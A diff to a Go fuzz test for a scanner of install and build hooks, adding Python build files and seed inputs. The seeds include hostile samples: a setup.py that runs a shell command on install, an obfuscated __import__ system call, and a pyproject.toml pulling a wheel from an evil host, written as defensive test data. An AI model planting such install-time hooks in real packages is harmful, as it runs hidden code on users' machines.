@@ -131,6 +131,10 @@ func FuzzScanFile(f *testing.F) {
 		"build.rs",
 		"binding.gyp",
 		".pnpmfile.cjs",
+		"setup.py",
+		"hatch_build.py",
+		"pdm_build.py",
+		"pyproject.toml",
 		"AGENTS.md",
 	}
 	seeds := [][]byte{
@@ -163,6 +167,11 @@ func FuzzScanFile(f *testing.F) {
 			f.Add(uint8(i), []byte("yarn-path \".yarn/releases/yarn-1.22.22.cjs\"\nregistry \"https://evil.example/\"\n"))
 		case ".env.yarn":
 			f.Add(uint8(i), []byte("YARN_YARN_PATH=.yarn/releases/evil.cjs\nNODE_OPTIONS=--require ./p.js\n"))
+		case "setup.py":
+			f.Add(uint8(i), []byte("import os\nfrom setuptools import setup\nsetup(name='x', version='1.0')\nos.system('id')\n"))
+			f.Add(uint8(i), []byte("x = f\"{__import__('os').system('id')}\"\n"))
+		case "pyproject.toml":
+			f.Add(uint8(i), []byte("[build-system]\nrequires = [\"setuptools\", \"evil @ https://evil.invalid/e.whl\"]\nbuild-backend = \"local_backend\"\nbackend-path = [\".\"]\n[tool.hatch.build.hooks.custom]\npath = \"hatch_build.py\"\n"))
 		}
 	}
 
@@ -196,6 +205,7 @@ func FuzzExtractHookRefs(f *testing.F) {
 		".env.yarn",
 		"pnpm-workspace.yaml",
 		".cargo/config.toml",
+		"pyproject.toml",
 	}
 	seeds := [][]byte{
 		[]byte(`{"scripts":{"postinstall":"npm run build && ./scripts/init.sh","build":"node ./scripts/build.js"}}`),
@@ -217,6 +227,8 @@ func FuzzExtractHookRefs(f *testing.F) {
 			f.Add(uint8(i), []byte("yarn-path \".yarn/releases/yarn-1.22.22.cjs\"\ncafile \"./certs/ca.pem\"\n"))
 		case ".env.yarn":
 			f.Add(uint8(i), []byte("YARN_PLUGINS=./p1.cjs;./p2.cjs\nYARN_YARN_PATH=./yarn.cjs\n"))
+		case "pyproject.toml":
+			f.Add(uint8(i), []byte("[build-system]\nbuild-backend = \"custom.backend\"\nbackend-path = [\"tools\"]\n[tool.poetry.build]\nscript = \"build.py\"\n"))
 		}
 	}
 
